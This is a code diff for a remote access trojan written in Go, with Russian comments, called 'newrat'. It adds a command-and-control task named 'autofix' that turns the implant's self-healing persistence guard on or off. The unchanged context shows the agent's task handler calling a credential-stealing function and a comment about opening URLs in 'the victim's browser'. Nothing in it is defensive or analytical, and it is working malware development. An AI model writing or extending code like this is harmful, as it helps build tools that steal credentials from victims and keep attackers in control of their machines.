@@ -53,6 +53,7 @@ type Agent struct {
 	hostname string
 	username string
 	wake     chan *c2.Task
+	noHeal   bool
 }
 
 // LoadConfig ищет JSON-конфиг: $NEWRAT_CONFIG → exe-dir → %APPDATA%\newrat → %ProgramData%\newrat.
@@ -446,6 +447,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "autofix":
+		payload, herr = a.autofix(arg)
 	case "selftest":
 		payload, herr = selfTest()
 	case "signed":
@@ -575,6 +578,20 @@ func packsTemp(cmd string) bool {
 func lowDisk() bool {
 	mb, err := freeTempMB()
 	return err == nil && mb < 150
+}
+
+// autofix — вкл/выкл самопочинку (off|on), состояние в конфиге.
+func (a *Agent) autofix(arg string) (string, error) {
+	v := strings.ToLower(strings.TrimSpace(arg))
+	if v == "" {
+		return fmt.Sprintf("autofix=%v", !a.noHeal), nil
+	}
+	if v != "off" && v != "on" {
+		return "", fmt.Errorf("autofix: on|off")
+	}
+	a.noHeal = v == "off"
+	guardToggle(!a.noHeal)
+	return fmt.Sprintf("autofix=%s", v), nil
 }
 
 // openURL — открыть адрес в браузере жертвы.
